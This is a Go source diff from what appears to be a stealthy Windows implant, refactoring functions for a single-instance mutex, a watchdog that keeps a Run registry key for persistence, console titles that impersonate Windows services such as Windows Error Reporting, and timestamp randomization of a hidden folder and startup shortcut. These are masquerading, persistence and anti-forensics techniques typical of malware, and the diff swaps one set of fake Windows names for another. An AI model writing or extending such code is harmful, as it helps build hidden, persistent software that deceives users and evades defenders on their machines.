@@ -70,7 +70,7 @@ func (g *windowsGuardProcesses) goroutine2_MutexCheck() {
 	kernel32 := windows.NewLazyDLL("kernel32.dll")
 	procCreateMutexW := kernel32.NewProc("CreateMutexW")
 
-	mutexName, err := windows.UTF16PtrFromString("Global\\WindowsSecurityHealth")
+	mutexName, err := windows.UTF16PtrFromString(constants.MutexName_Windows)
 	if err != nil {
 		return
 	}
@@ -91,7 +91,7 @@ func (g *windowsGuardProcesses) goroutine3_RegistryWatchdog() {
 		time.Sleep(1 * time.Minute)
 
 		keyPath := `Software\Microsoft\Windows\CurrentVersion\Run`
-		valueName := "Windows Security Health"
+		valueName := constants.RunValueName_Windows
 
 		key, err := registry.OpenKey(
 			registry.CURRENT_USER,
@@ -130,9 +130,9 @@ func disguiseProcessWindows() {
 	procSetConsoleTitle := kernel32.NewProc("SetConsoleTitleW")
 
 	fakeTitles := []string{
-		"Windows Security Health Service",
-		"Microsoft Windows Operating System",
-		"Windows Update Service",
+		"CrashReporter",
+		"Crash Dumps Manager",
+		"Windows Error Reporting",
 	}
 
 	titleIndex := time.Now().Unix() % int64(len(fakeTitles))
@@ -207,7 +207,7 @@ func randomizeTimestampsWindows() {
 
 	paths := []string{
 		constants.HiddenPath_Windows,
-		filepath.Join(os.Getenv("APPDATA"), "Microsoft", "Windows", "Start Menu", "Programs", "Startup", "WindowsSecurity.lnk"),
+		constants.StartupLnkPath_Windows,
 	}
 
 	for _, path := range paths {
